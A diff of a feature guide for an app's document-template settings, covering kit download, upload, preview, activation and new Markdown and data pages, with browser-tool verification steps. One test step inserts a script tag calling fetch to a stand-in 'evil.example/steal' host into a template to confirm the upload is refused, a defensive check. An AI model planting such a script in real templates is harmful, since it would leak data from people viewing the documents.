@@ -1,6 +1,6 @@
 # Settings: document templates
 
-Settings → Document templates is how documents look: download the templates as a kit (a zip with a guide, the templates, sample documents and a `preview.html` that draws every sample from disk), upload an edited kit as a new version, preview any version on a real document, and activate one, roll back or reset to Standard. Every document page, Print and the server's PDF draw with the active version.
+Settings → Document templates is how documents look: download the templates as a kit (a zip with a guide, the templates, sample documents and a `preview.html` that draws every sample from disk), upload an edited kit as a new version, preview any version on a real document, and activate one, roll back or reset to Standard. Every document page, Print and the server's PDF draw with the active version. The kit also holds pages: written pages in Markdown (`pages/`), a data page (`data-pages/`) and a block (`blocks/`) for each data source, previewed on any job.
 
 ## Sub-features
 
@@ -8,6 +8,7 @@ Settings → Document templates is how documents look: download the templates as
 - `kit-preview` opens the unzipped `preview.html` from `file://` and shows any sample, at screen or print size, with its data; a logo a template names from `theme/assets/` shows too.
 - `bundle-upload` checks an uploaded kit and keeps it as a new version (`Uploaded as version N`), or refuses it naming the file and line, keeping nothing.
 - `bundle-preview` draws any document of any job with one version, in a frame titled `<document>, drawn with version N`.
+- `page-preview` draws a written page (`Cover letter`, `About`, `Terms`, `Construction agreement`) or a data page (`Contract summary`, `Payment schedule`…) on any job with one version, in a frame titled `<page>, drawn with version N`, with one of the job's documents (`With document`), and lists warnings (an empty merge field, a source whose feature is off) above it.
 - `bundle-activate` makes a version the one documents use (owners and admins); `Roll back to version N` and `Reset to Standard` undo it. History (`/changes`) lists each.
 
 ## How to get to it (user POV)
@@ -37,6 +38,9 @@ Preconditions:
 - **A refused upload.** Copy the unzipped kit again, put `<script>fetch("https://evil.example/steal")</script>` before `</article>` in `documents/document.mustache`, zip it and upload it as above. `bt wait --text "wasn't uploaded"`; `bt text --role alert` reads `script-kit.zip wasn't uploaded, and nothing was kept: …` and `documents/document.mustache, line 85: has a <script>, …`. `bt db documentBundles` and `bt db bundleFiles` hold as many records as before, also after `bt reload`.
 - **A logo.** Add `theme/assets/logo.png` (under 2 MB: `magick -size 420x420 xc: +noise Random logo.png` makes about 1 MB) and `<img class="logo" alt="Acme" src="../theme/assets/logo.png" style="width: 48px; height: 48px; float: left">` before `<div class="bd-company">` in the layout. Upload, preview: the logo is drawn (from this browser's stored copy, written in as `data:`). One over 2 MB is refused naming `theme/assets/logo.png`.
 - **Roll back.** With version 3 active, `Roll back to version 2` makes version 2 active (`In use` says so).
+- **Preview a page.** In a version's preview, `bt select --in "listitem:Version 1" --role combobox --name Show --exact --value "Cover letter"` (the `Show` list groups Documents, Pages and Data pages). `With document` appears, set to the job's approved proposal (else its newest, else None). `bt text --css 'iframe[title="Cover letter, drawn with version 1"] >> internal:control=enter-frame >> .bd-written'` reads the letter: on `2243 Lincoln - Remodel` it is addressed to `Harper Household`, `2243 Lincoln Way`; switch `bt select --role combobox --name Job --exact --value "697 Ridge - Remodel"` and it reads `Sam Ortiz`, `538 Market Street` (cross-check `bt db accounts --where "name=Sam Ortiz" --fields name,address`). `Construction agreement` on Lincoln reads `The contract price is $908,963.25`, with the contract summary, payments and allowance tables. A data page: `--value "Contract summary"`. Screenshot with `bt screenshot --frame "<page>, drawn with version 1"`.
+- **Change a page.** In the unzipped kit, add a sentence to `pages/terms.md` (after the first paragraph), zip and upload it as above (`Uploaded as version 2`; `bt db bundleFiles` gains the kit's page files, shared from then on). Preview version 2, `Show` `Terms`: `bt wait --text "<your sentence>"`. Version 1 (made before pages) draws Standard's terms, without it: `bt count --text "<your sentence>"` with its preview open reads 0.
+- **A refused page.** Append `Pay at [the portal](https://pay.example/{{document.number}}).` to `pages/cover-letter.md`, zip and upload: `bt text --role alert` reads `pages/cover-letter.md, line 19: puts the merge field {{document.number}} in a link's address, …`, and `bt db documentBundles` has no new version.
 - **Proof.** `bt screenshot --path document-templates/settings.png`, `bt snapshot --in main --path document-templates/settings.aria.txt` and `bt errors` (reads `none`).
 
 ## Gotchas
@@ -45,5 +49,8 @@ Preconditions:
 - `bt goto` with a `file://` address doesn't wait for the app's sidebar; go back to the app with `bt goto /settings`.
 - **Use my folder…** in `preview.html` opens the machine's folder picker, which a headless run can't answer. `npm run test:documents` covers it.
 - The `Kit to upload` input is hidden behind the `Upload kit` button: drive it with `bt upload --css 'input[type=file]'`.
+- `--label Job` also matches the `Show` list (its label holds option text): use `--role combobox --name Job --exact`.
+- `preview.html` in the kit draws documents only; pages and data pages are previewed in the app. The warnings list above a page's frame is `list "Warnings"`; it's absent when there are none.
+- Pages aren't on any document's page or in any PDF yet (layouts, D10, put them into packages).
 - `bt start --pdf`'s fake database holds fresh sample data, not this browser's versions, so its PDFs are Standard's whatever is active here. That a PDF draws with the active version is proven by `scripts/pdf.test.ts` (`npm run test:agent`).
 - Members (not owners or admins) aren't offered Activate, Roll back or Reset, and the database refuses them; that needs `npm run dev:live` with a member's account, and `npm run test:db`.
